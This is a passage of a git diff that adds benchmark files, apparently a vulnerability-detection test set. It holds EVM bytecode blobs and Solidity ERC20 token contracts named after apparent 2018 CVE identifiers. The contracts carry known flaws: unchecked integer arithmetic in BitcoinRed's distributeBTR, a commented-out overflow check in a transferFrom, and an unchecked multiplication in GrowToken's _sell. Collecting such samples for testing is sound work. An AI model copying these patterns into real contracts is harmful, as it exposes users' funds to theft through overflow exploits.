ffffffffffffffffffffffffff16815260200190815260200160002060008373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002054905092915050565b60095481565b60006001905090565b80151561140157600080fd5b50565b6000611412838311156113f5565b8183039050929150505600a165627a7a72305820440b35ba7ee8d38d3f919480e3498fd40f03c6e105e18449f824cdb39a54b9e10029
+\ No newline at end of file
+diff --git a/benchmarks/B1_subset/bin/2018-13722.bin b/benchmarks/B1_subset/bin/2018-13722.bin
+new file mode 100644
+index 0000000..0c84355
+--- /dev/null
++++ b/benchmarks/B1_subset/bin/2018-13722.bin
+@@ -0,0 +1 @@
++60806040523480156200001157600080fd5b506040516200239f3803806200239f83398101806040528101908080519060200190929190805182019291906020018051820192919060200180519060200190929190805190602001909291905050508480600360006101000a81548173ffffffffffffffffffffffffffffffffffffffff021916908373ffffffffffffffffffffffffffffffffffffffff160217905550508360069080519060200190620000bc92919062000174565b508260079080519060200190620000d592919062000174565b50816000819055508060088190555081600160008773ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff1681526020019081526020016000208190555084600960006101000a81548173ffffffffffffffffffffffffffffffffffffffff021916908373ffffffffffffffffffffffffffffffffffffffff160217905550505050505062000223565b828054600181600116156101000203166002900490600052602060002090601f016020900481019282601f10620001b757805160ff1916838001178555620001e8565b82800160010185558215620001e8579182015b82811115620001e7578251825591602001919060010190620001ca565b5b509050620001f79190620001fb565b5090565b6200022091905b808211156200021c57600081600090555060010162000202565b5090565b90565b61216c80620002336000396000f300608060405260043610610149576000357c0100000000000000000000000000000000000000000000000000000000900463ffffffff16806306fdde031461014e578063095ea7b3146101de57806318160ddd1461024357806323b872dd1461026e578063313ce567146102f357806340c10f191461031e57806342966c681461036b57806342c1867b1461039857806343214675146103f357806345977d03146104425780635de4ccb01461046f578063600440cb146104c657806370a082311461051d5780638444b391146105745780638da5cb5b146105ad57806395d89b41146106045780639738968c14610694578063a9059cbb146106c3578063ac3cb72c14610728578063c752ff621461078d578063d7e7088a146107b8578063dd62ed3e146107fb578063e2301d0214610872578063fccc2813146108d7578063ffeb7d751461092e575b600080fd5b34801561015a57600080fd5b50610163610971565b6040518080602001828103825283818151815260200191508051906020019080838360005b838110156101a3578082015181840152602081019050610188565b50505050905090810190601f1680156101d05780820380516001836020036101000a031916815260200191505b509250505060405180910390f35b3480156101ea57600080fd5b50610229600480360381019080803573ffffffffffffffffffffffffffffffffffffffff16906020019092919080359060200190929190505050610a0f565b604051808215151515815260200191505060405180910390f35b34801561024f57600080fd5b50610258610b98565b6040518082815260200191505060405180910390f35b34801561027a57600080fd5b506102d9600480360381019080803573ffffffffffffffffffffffffffffffffffffffff169060200190929190803573ffffffffffffffffffffffffffffffffffffffff16906020019092919080359060200190929190505050610b9e565b604051808215151515815260200191505060405180910390f35b3480156102ff57600080fd5b50610308610e33565b6040518082815260200191505060405180910390f35b34801561032a57600080fd5b50610369600480360381019080803573ffffffffffffffffffffffffffffffffffffffff16906020019092919080359060200190929190505050610e39565b005b34801561037757600080fd5b5061039660048036038101908080359060200190929190505050610f75565b005b3480156103a457600080fd5b506103d9600480360381019080803573ffffffffffffffffffffffffffffffffffffffff169060200190929190505050611087565b604051808215151515815260200191505060405180910390f35b3480156103ff57600080fd5b50610440600480360381019080803573ffffffffffffffffffffffffffffffffffffffff1690602001909291908035151590602001909291905050506110a7565b005b34801561044e57600080fd5b5061046d600480360381019080803590602001909291905050506111cd565b005b34801561047b57600080fd5b50610484611444565b604051808273ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200191505060405180910390f35b3480156104d257600080fd5b506104db61146a565b604051808273ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200191505060405180910390f35b34801561052957600080fd5b5061055e600480360381019080803573ffffffffffffffffffffffffffffffffffffffff169060200190929190505050611490565b6040518082815260200191505060405180910390f35b34801561058057600080fd5b506105896114d9565b6040518082600481111561059957fe5b60ff16815260200191505060405180910390f35b3480156105b957600080fd5b506105c2611558565b604051808273ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200191505060405180910390f35b34801561061057600080fd5b5061061961157e565b6040518080602001828103825283818151815260200191508051906020019080838360005b8381101561065957808201518184015260208101905061063e565b50505050905090810190601f1680156106865780820380516001836020036101000a031916815260200191505b509250505060405180910390f35b3480156106a057600080fd5b506106a961161c565b604051808215151515815260200191505060405180910390f35b3480156106cf57600080fd5b5061070e600480360381019080803573ffffffffffffffffffffffffffffffffffffffff16906020019092919080359060200190929190505050611625565b604051808215151515815260200191505060405180910390f35b34801561073457600080fd5b50610773600480360381019080803573ffffffffffffffffffffffffffffffffffffffff169060200190929190803590602001909291905050506117c6565b604051808215151515815260200191505060405180910390f35b34801561079957600080fd5b506107a26119d6565b6040518082815260200191505060405180910390f35b3480156107c457600080fd5b506107f9600480360381019080803573ffffffffffffffffffffffffffffffffffffffff1690602001909291905050506119dc565b005b34801561080757600080fd5b5061085c600480360381019080803573ffffffffffffffffffffffffffffffffffffffff169060200190929190803573ffffffffffffffffffffffffffffffffffffffff169060200190929190505050611cfe565b6040518082815260200191505060405180910390f35b34801561087e57600080fd5b506108bd600480360381019080803573ffffffffffffffffffffffffffffffffffffffff16906020019092919080359060200190929190505050611d85565b604051808215151515815260200191505060405180910390f35b3480156108e357600080fd5b506108ec612025565b604051808273ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200191505060405180910390f35b34801561093a57600080fd5b5061096f600480360381019080803573ffffffffffffffffffffffffffffffffffffffff16906020019092919050505061202a565b005b60068054600181600116156101000203166002900480601f016020809104026020016040519081016040528092919081815260200182805460018160011615610100020316600290048015610a075780601f106109dc57610100808354040283529160200191610a07565b820191906000526020600020905b8154815290600101906020018083116109ea57829003601f168201915b505050505081565b6000808214158015610a9e57506000600260003373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002060008573ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff1681526020019081526020016000205414155b15610aa857600080fd5b81600260003373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002060008573ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff168152602001908152602001600020819055508273ffffffffffffffffffffffffffffffffffffffff163373ffffffffffffffffffffffffffffffffffffffff167f8c5be1e5ebec7d5bd14f71427d1e84f3dd0314c0f7b2291e5b200ac8c7c3b925846040518082815260200191505060405180910390a36001905092915050565b60005481565b600080600260008673ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002060003373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff168152602001908152602001600020549050610c69600160008673ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002054846120ee565b600160008673ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002081905550610cf5600160008773ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff1681526020019081526020016000205484612118565b600160008773ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002081905550610d428184612118565b600260008773ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002060003373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff168152602001908152602001600020819055508373ffffffffffffffffffffffffffffffffffffffff168573ffffffffffffffffffffffffffffffffffffffff167fddf252ad1be2c89b69c2b068fc378daa952ba7f163c4a11628f55a4df523b3ef856040518082815260200191505060405180910390a360019150509392505050565b60085481565b600a60003373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002060009054906101000a900460ff161515610e9157600080fd5b806000540160008190555080600160008473ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff1681526020019081526020016000205401600160008473ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff168152602001908152602001600020819055508173ffffffffffffffffffffffffffffffffffffffff1660007fddf252ad1be2c89b69c2b068fc378daa952ba7f163c4a11628f55a4df523b3ef836040518082815260200191505060405180910390a35050565b6000339050610fc3600160008373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff1681526020019081526020016000205483612118565b600160008373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff1681526020019081526020016000208190555061101260005483612118565b6000819055507f696de425f79f4a40bc6d2122ca50507f0efbeabbff86a84871b7196ab8ea8df78183604051808373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff1681526020018281526020019250505060405180910390a15050565b600a6020528060005260406000206000915054906101000a900460ff1681565b600960009054906101000a900473ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff163373ffffffffffffffffffffffffffffffffffffffff1614151561110357600080fd5b80600a60008473ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002060006101000a81548160ff0219169083151502179055507f4b0adf6c802794c7dde28a08a4e07131abcff3bf9603cd71f14f90bec7865efa8282604051808373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff168152602001821515151581526020019250505060405180910390a15050565b60006111d76114d9565b9050600360048111156111e657fe5b8160048111156111f257fe5b1480611213575060048081111561120557fe5b81600481111561121157fe5b145b151561121e57600080fd5b600082141561122c57600080fd5b611275600160003373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff1681526020019081526020016000205483612118565b600160003373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff168152602001908152602001600020819055506112c460005483612118565b6000819055506112d6600554836120ee565b600581905550600460009054906101000a900473ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff1663753e88e533846040518363ffffffff167c0100000000000000000000000000000000000000000000000000000000028152600401808373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200182815260200192505050600060405180830381600087803b1580156113a157600080fd5b505af11580156113b5573d6000803e3d6000fd5b50505050600460009054906101000a900473ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff163373ffffffffffffffffffffffffffffffffffffffff167f7e5c344a8141a805725cb476f76c6953b842222b967edd1f78ddb6e8b3f397ac846040518082815260200191505060405180910390a35050565b600460009054906101000a900473ffffffffffffffffffffffffffffffffffffffff1681565b600360009054906101000a900473ffffffffffffffffffffffffffffffffffffffff1681565b6000600160008373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff168152602001908152602001600020549050919050565b60006114e361161c565b15156114f25760019050611555565b6000600460009054906101000a900473ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16141561153c5760029050611555565b600060055414156115505760039050611555565b600490505b90565b600960009054906101000a900473ffffffffffffffffffffffffffffffffffffffff1681565b60078054600181600116156101000203166002900480601f0160208091040260200160405190810160405280929190818152602001828054600181600116156101000203166002900480156116145780601f106115e957610100808354040283529160200191611614565b820191906000526020600020905b8154815290600101906020018083116115f757829003601f168201915b505050505081565b60006001905090565b6000604060048101600036905014151561163e57600080fd5b611687600160003373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff1681526020019081526020016000205484612118565b600160003373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002081905550611713600160008673ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002054846120ee565b600160008673ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff168152602001908152602001600020819055508373ffffffffffffffffffffffffffffffffffffffff163373ffffffffffffffffffffffffffffffffffffffff167fddf252ad1be2c89b69c2b068fc378daa952ba7f163c4a11628f55a4df523b3ef856040518082815260200191505060405180910390a3600191505092915050565b60008060406004810160003690501415156117e057600080fd5b600260003373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002060008673ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002054915061186982856120ee565b600260003373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002060008773ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff168152602001908152602001600020819055508473ffffffffffffffffffffffffffffffffffffffff163373ffffffffffffffffffffffffffffffffffffffff167f8c5be1e5ebec7d5bd14f71427d1e84f3dd0314c0f7b2291e5b200ac8c7c3b925600260003373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002060008973ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff168152602001908152602001600020546040518082815260200191505060405180910390a360019250505092915050565b60055481565b6119e461161c565b15156119ef57600080fd5b60008173ffffffffffffffffffffffffffffffffffffffff161415611a1357600080fd5b600360009054906101000a900473ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff163373ffffffffffffffffffffffffffffffffffffffff16141515611a6f57600080fd5b600480811115611a7b57fe5b611a836114d9565b6004811115611a8e57fe5b1415611a9957600080fd5b80600460006101000a81548173ffffffffffffffffffffffffffffffffffffffff021916908373ffffffffffffffffffffffffffffffffffffffff160217905550600460009054906101000a900473ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff166361d3d7a66040518163ffffffff167c0100000000000000000000000000000000000000000000000000000000028152600401602060405180830381600087803b158015611b6057600080fd5b505af1158015611b74573d6000803e3d6000fd5b505050506040513d6020811015611b8a57600080fd5b81019080805190602001909291905050501515611ba657600080fd5b600054600460009054906101000a900473ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16634b2ba0dd6040518163ffffffff167c0100000000000000000000000000000000000000000000000000000000028152600401602060405180830381600087803b158015611c2f57600080fd5b505af1158015611c43573d6000803e3d6000fd5b505050506040513d6020811015611c5957600080fd5b8101908080519060200190929190505050141515611c7657600080fd5b7f7845d5aa74cc410e35571258d954f23b82276e160fe8c188fa80566580f279cc600460009054906101000a900473ffffffffffffffffffffffffffffffffffffffff16604051808273ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200191505060405180910390a150565b6000600260008473ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002060008373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002054905092915050565b6000806040600481016000369050141515611d9f57600080fd5b600260003373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002060008673ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002054915081841115611ead576000600260003373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002060008773ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002081905550611f38565b611eb78285612118565b600260003373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002060008773ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff168152602001908152602001600020819055505b8473ffffffffffffffffffffffffffffffffffffffff163373ffffffffffffffffffffffffffffffffffffffff167f8c5be1e5ebec7d5bd14f71427d1e84f3dd0314c0f7b2291e5b200ac8c7c3b925600260003373ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200190815260200160002060008973ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff168152602001908152602001600020546040518082815260200191505060405180910390a360019250505092915050565b600081565b60008173ffffffffffffffffffffffffffffffffffffffff16141561204e57600080fd5b600360009054906101000a900473ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff163373ffffffffffffffffffffffffffffffffffffffff161415156120aa57600080fd5b80600360006101000a81548173ffffffffffffffffffffffffffffffffffffffff021916908373ffffffffffffffffffffffffffffffffffffffff16021790555050565b600080828401905061210e8482101580156121095750838210155b612131565b8091505092915050565b600061212683831115612131565b818303905092915050565b80151561213d57600080fd5b505600a165627a7a723058203b83a7fddfc1f3e9a3275c13c71123af2d107dc8363ebd7043eb67e6b2bc14a40029
+\ No newline at end of file
+diff --git a/benchmarks/B1_subset/sol/2018-11687.sol b/benchmarks/B1_subset/sol/2018-11687.sol
+new file mode 100644
+index 0000000..7e0af38
+--- /dev/null
++++ b/benchmarks/B1_subset/sol/2018-11687.sol
+@@ -0,0 +1,99 @@
++pragma solidity ^0.4.13;
++
++contract ERC20 {
++     function totalSupply() constant returns (uint256 totalSupply);
++     function balanceOf(address _owner) constant returns (uint256 balance);
++     function transfer(address _to, uint256 _value) returns (bool success);
++     function transferFrom(address _from, address _to, uint256 _value) returns (bool success);
++     function approve(address _spender, uint256 _value) returns (bool success);
++     function allowance(address _owner, address _spender) constant returns (uint256 remaining);
++     event Transfer(address indexed _from, address indexed _to, uint256 _value);
++     event Approval(address indexed _owner, address indexed _spender, uint256 _value);
++ }
++  
++  contract BitcoinRed is ERC20 {
++     string public constant symbol = "BTCR";
++     string public constant name = "Bitcoin Red";
++     uint8 public constant decimals = 8;
++     uint256 _totalSupply = 21000000 * 10**8;
++     
++
++     address public owner;
++  
++     mapping(address => uint256) balances;
++  
++     mapping(address => mapping (address => uint256)) allowed;
++     
++  
++     function BitcoinRed() {
++         owner = msg.sender;
++         balances[owner] = 21000000 * 10**8;
++     }
++     
++     modifier onlyOwner() {
++        require(msg.sender == owner);
++        _;
++    }
++     
++     
++     function distributeBTR(address[] addresses) onlyOwner {
++         for (uint i = 0; i < addresses.length; i++) {
++             balances[owner] -= 2000 * 10**8;
++             balances[addresses[i]] += 2000 * 10**8;
++             Transfer(owner, addresses[i], 2000 * 10**8);
++         }
++     }
++     
++  
++     function totalSupply() constant returns (uint256 totalSupply) {
++         totalSupply = _totalSupply;
++     }
++  
++
++     function balanceOf(address _owner) constant returns (uint256 balance) {
++        return balances[_owner];
++     }
++ 
++     function transfer(address _to, uint256 _amount) returns (bool success) {
++         if (balances[msg.sender] >= _amount 
++            && _amount > 0
++             && balances[_to] + _amount > balances[_to]) {
++             balances[msg.sender] -= _amount;
++             balances[_to] += _amount;
++             Transfer(msg.sender, _to, _amount);
++            return true;
++         } else {
++             return false;
++         }
++     }
++     
++     
++     function transferFrom(
++         address _from,
++         address _to,
++         uint256 _amount
++     ) returns (bool success) {
++         if (balances[_from] >= _amount
++             && allowed[_from][msg.sender] >= _amount
++             && _amount > 0
++             && balances[_to] + _amount > balances[_to]) {
++             balances[_from] -= _amount;
++             allowed[_from][msg.sender] -= _amount;
++             balances[_to] += _amount;
++             Transfer(_from, _to, _amount);
++             return true;
++         } else {
++            return false;
++         }
++     }
++ 
++     function approve(address _spender, uint256 _amount) returns (bool success) {
++         allowed[msg.sender][_spender] = _amount;
++        Approval(msg.sender, _spender, _amount);
++         return true;
++     }
++  
++     function allowance(address _owner, address _spender) constant returns (uint256 remaining) {
++         return allowed[_owner][_spender];
++    }
++}
+diff --git a/benchmarks/B1_subset/sol/2018-13144.sol b/benchmarks/B1_subset/sol/2018-13144.sol
+new file mode 100644
+index 0000000..0dadf16
+--- /dev/null
++++ b/benchmarks/B1_subset/sol/2018-13144.sol
+@@ -0,0 +1,103 @@
++pragma solidity ^0.4.8;
++contract Token{
++    // token总量，默认会为public变量生成一个getter函数接口，名称为totalSupply().
++    uint256 public totalSupply;
++
++    /// 获取账户_owner拥有token的数量 
++    function balanceOf(address _owner) constant returns (uint256 balance);
++
++    //从消息发送者账户中往_to账户转数量为_value的token
++    function transfer(address _to, uint256 _value) returns (bool success);
++
++    //从账户_from中往账户_to转数量为_value的token，与approve方法配合使用
++    function transferFrom(address _from, address _to, uint256 _value) returns   
++    (bool success);
++
++    //消息发送账户设置账户_spender能从发送账户中转出数量为_value的token
++    function approve(address _spender, uint256 _value) returns (bool success);
++
++    //获取账户_spender可以从账户_owner中转出token的数量
++    function allowance(address _owner, address _spender) constant returns 
++    (uint256 remaining);
++
++    //发生转账时必须要触发的事件 
++    event Transfer(address indexed _from, address indexed _to, uint256 _value);
++
++    //当函数approve(address _spender, uint256 _value)成功执行时必须触发的事件
++    event Approval(address indexed _owner, address indexed _spender, uint256 
++    _value);
++}
++
++contract StandardToken is Token {
++    function transfer(address _to, uint256 _value) returns (bool success) {
++        //默认totalSupply 不会超过最大值 (2^256 - 1).
++        //如果随着时间的推移将会有新的token生成，则可以用下面这句避免溢出的异常
++        //require(balances[msg.sender] >= _value && balances[_to] + _value > balances[_to]);
++        require(balances[msg.sender] >= _value);
++        balances[msg.sender] -= _value;//从消息发送者账户中减去token数量_value
++        balances[_to] += _value;//往接收账户增加token数量_value
++        Transfer(msg.sender, _to, _value);//触发转币交易事件
++        return true;
++    }
++
++
++    function transferFrom(address _from, address _to, uint256 _value) returns 
++    (bool success) {
++        //require(balances[_from] >= _value && allowed[_from][msg.sender] >= 
++        // _value && balances[_to] + _value > balances[_to]);
++        require(balances[_from] >= _value && allowed[_from][msg.sender] >= _value);
++        balances[_to] += _value;//接收账户增加token数量_value
++        balances[_from] -= _value; //支出账户_from减去token数量_value
++        allowed[_from][msg.sender] -= _value;//消息发送者可以从账户_from中转出的数量减少_value
++        Transfer(_from, _to, _value);//触发转币交易事件
++        return true;
++    }
++    function balanceOf(address _owner) constant returns (uint256 balance) {
++        return balances[_owner];
++    }
++
++
++    function approve(address _spender, uint256 _value) returns (bool success)   
++    {
++        allowed[msg.sender][_spender] = _value;
++        Approval(msg.sender, _spender, _value);
++        return true;
++    }
++
++
++    function allowance(address _owner, address _spender) constant returns (uint256 remaining) {
++        return allowed[_owner][_spender];//允许_spender从_owner中转出的token数
++    }
++    mapping (address => uint256) balances;
++    mapping (address => mapping (address => uint256)) allowed;
++}
++
++contract HumanStandardToken is StandardToken { 
++
++    /* Public variables of the token */
++    string public name;                   //名称: eg Simon Bucks
++    uint8 public decimals;               //最多的小数位数，How many decimals to show. ie. There could 1000 base units with 3 decimals. Meaning 0.980 SBX = 980 base units. It's like comparing 1 wei to 1 ether.
++    string public symbol;               //token简称: eg SBX
++    string public version = 'H0.1';    //版本
++
++    function HumanStandardToken(uint256 _initialAmount, string _tokenName, uint8 _decimalUnits, string _tokenSymbol) {
++        balances[msg.sender] = _initialAmount; // 初始token数量给予消息发送者
++        totalSupply = _initialAmount;         // 设置初始总量
++        name = _tokenName;                   // token名称
++        decimals = _decimalUnits;           // 小数位数
++        symbol = _tokenSymbol;             // token简称
++    }
++
++    /* Approves and then calls the receiving contract */
++    
++    function approveAndCall(address _spender, uint256 _value, bytes _extraData) returns (bool success) {
++        allowed[msg.sender][_spender] = _value;
++        Approval(msg.sender, _spender, _value);
++        //call the receiveApproval function on the contract you want to be notified. This crafts the function signature manually so one doesn't have to include a contract in here just for this.
++        //receiveApproval(address _from, uint256 _value, address _tokenContract, bytes _extraData)
++        //it is assumed that when does this that the call *should* succeed, otherwise one would use vanilla approve instead.
++        require(_spender.call(bytes4(bytes32(sha3("receiveApproval(address,uint256,address,bytes)"))), msg.sender, _value, this, _extraData));
++        return true;
++    }
++
++}
+diff --git a/benchmarks/B1_subset/sol/2018-13325.sol b/benchmarks/B1_subset/sol/2018-13325.sol
+new file mode 100644
+index 0000000..3df76fb
+--- /dev/null
++++ b/benchmarks/B1_subset/sol/2018-13325.sol
+@@ -0,0 +1,176 @@
++pragma solidity ^0.4.18;
++interface tokenRecipient{
++    function receiveApproval(address _from,uint256 _value,address _token,bytes _extraData) external ;
++}
++contract GrowToken{
++    //public var
++    address public owner;
++    string public name;
++    string public symbol;
++    uint8 public decimals;
++    uint256 public totalSupply;
++    uint256 public sellPrice; //grow to wei not eth!
++    uint256 public buyPrice;
++    bool public sellOpen;
++    bool public buyOpen;
++    
++    //store token data set
++    mapping(address => uint256) public balanceOf;
++    //transition limite
++    mapping(address => mapping(address => uint256)) public allowance;
++    //freeze account 
++    mapping(address=>bool) public frozenAccount;
++    
++    //event for transition
++    event Transfer(address indexed from,address indexed to , uint256 value);
++    //event for allowance
++    event Approval(address indexed owner,address indexed spender,uint256 value);
++    //event for freeze/unfreeze Account 
++    event FrozenFunds(address target,bool freeze);
++    //TODO event for sell token , do't need it now
++    event SellToken(address seller,uint256 sellPrice, uint256 amount,uint256 getEth);
++    //TODO event for buy token , do't need it now 
++    event BuyToken(address buyer,uint256 buyPrice,uint256 amount,uint256 spendEth);
++    
++    modifier onlyOwner {
++        require(msg.sender == owner);
++        _;
++    }
++    //func constructor
++    function GrowToken() public {
++        owner = 0x757D7FbB9822b5033a6BBD4e17F95714942f921f;
++        name = "GROWCHAIN";
++        symbol = "GROW";
++        decimals = 8;
++        totalSupply = 5000000000 * 10 ** uint256(8);
++        
++        //init totalSupply to map(db)
++        balanceOf[owner] = totalSupply;
++    }
++    
++ function () public payable {  
++     if(msg.sender!=owner){
++         _buy();    
++     }
++ }
++ 
++    // public functions
++    // 1 Transfer tokens 
++    function transfer(address _to,uint256 _value) public{
++        require(!frozenAccount[msg.sender]);
++        if(_to == address(this)){
++          _sell(msg.sender,_value);
++        }else{
++            _transfer(msg.sender,_to,_value);
++        }
++    }
++    
++    // 2 Transfer Other's tokens ,who had approve some token to me 
++    function transferFrom(address _from,address _to,uint256 _value) public returns (bool success){
++        //validate the allowance 
++        require(!frozenAccount[_from]&&!frozenAccount[msg.sender]);
++        require(_value<=allowance[_from][msg.sender]);
++        //do action :sub allowance and do transfer 
++        allowance[_from][msg.sender] -= _value;
++        if(_to == address(this)){
++            _sell(_from,_value);
++        }else
++        {
++            _transfer(_from,_to,_value);
++        }
++        
++        return true;
++    }
++    //A is msg.sender or i 
++    //B is the person who has approve me to use his token or _from 
++    //C is the receipient or _to
++    
++    // 3 set allowance for other address,like B approve A(_spender) to use his token
++    function approve(address _spender,uint256 _value) public returns (bool success){
++        require(!frozenAccount[msg.sender]);
++        allowance[msg.sender][_spender] = _value;
++        return true;
++    }
++    // 4 allowance and notify the receipient/spender 
++    function approveAndCall(address _spender,uint256 _value,bytes _extraData)
++    public returns (bool success){
++        require(!frozenAccount[msg.sender]);
++        tokenRecipient spender = tokenRecipient(_spender);
++        if(approve(_spender,_value)){
++            spender.receiveApproval(msg.sender,_value,this,_extraData);
++            return true;
++        }
++    }
++    
++    // onlyOwner function 
++    // 11 freeze or unfreeze account 
++    function freezeAccount(address target,bool freeze)  onlyOwner public{
++        require(target!=owner);
++        frozenAccount[target] = freeze;
++        FrozenFunds(target,freeze);
++    }
++    // 12 transfer contract  Ownership to newOwner and transfer all balanceOf oldOwner to newOwner
++    function transferOwnership(address newOwner) onlyOwner public{
++        _transfer(owner,newOwner,balanceOf[owner]);
++        owner = newOwner;
++    }
++    // 13 set prices for sellPrice or buyPrice
++    function setPrices(uint256 newSellPrice,uint256 newBuyPrice) onlyOwner public{
++        sellPrice = newSellPrice;
++        buyPrice = newBuyPrice;
++    }
++    // 14 open/close user to  buy token 
++    function setBuyOpen(bool newBuyOpen) onlyOwner public{
++        require(buyPrice>0);
++        buyOpen = newBuyOpen;
++    }
++    // 15 open/close user to  sell token 
++    function setSellOpen(bool newSellOpen) onlyOwner public{
++        require(sellPrice>0);
++        sellOpen = newSellOpen;
++    }
++    // 16 transfer eth back to owner 
++    function transferEth(uint256 amount) onlyOwner public{
++        msg.sender.transfer(amount*10**uint256(18));
++    }
++    
++    //internal transfer function
++ // 1 _transfer
++    function _transfer(address _from,address _to, uint256 _value) internal {
++        //validate input and other internal limites
++        require(_to != 0x0);//check to address
++        require(balanceOf[_from] >= _value);//check from address has enough balance 
++        require(balanceOf[_to] + _value >balanceOf[_to]);//after transfer the balance of _to address is ok ,no overflow
++        uint256 previousBalances = balanceOf[_from]+balanceOf[_to];//store it for add asset to power the security
++        //do transfer:sub from _from address,and add to the _to address
++        balanceOf[_from] -= _value;
++        balanceOf[_to] += _value;
++        //after transfer: emit transfer event,and add asset for security
++        Transfer(_from,_to,_value);
++        assert(balanceOf[_from]+balanceOf[_to] == previousBalances);
++    }
++ // 2 _buy 
++    function _buy() internal returns (uint256 amount){
++        require(buyOpen);
++        require(buyPrice>0);
++        require(msg.value>0);
++        amount = msg.value / buyPrice;                    // calculates the amount
++        _transfer(owner,msg.sender,amount);
++        BuyToken(msg.sender,buyPrice,amount,msg.value);
++        return amount;                                    // ends function and returns
++    }
++    
++    // 3 _sell 
++    function _sell(address _from,uint256 amount) internal returns (uint256 revenue){
++        require(sellOpen);
++        require(!frozenAccount[_from]);
++        require(amount>0);
++        require(sellPrice>0);
++        require(_from!=owner);
++        _transfer(_from,owner,amount);
++        revenue = amount * sellPrice;
++        _from.transfer(revenue);                     // sends ether to the seller: it's important to do this last to prevent recursion attacks
++        SellToken(_from,sellPrice,amount,revenue);
++        return revenue;                                   // ends function and returns
++    }
++}
+diff --git a/benchmarks/B1_subset/sol/2018-13695.sol b/benchmarks/B1_subset/sol/2018-13695.sol
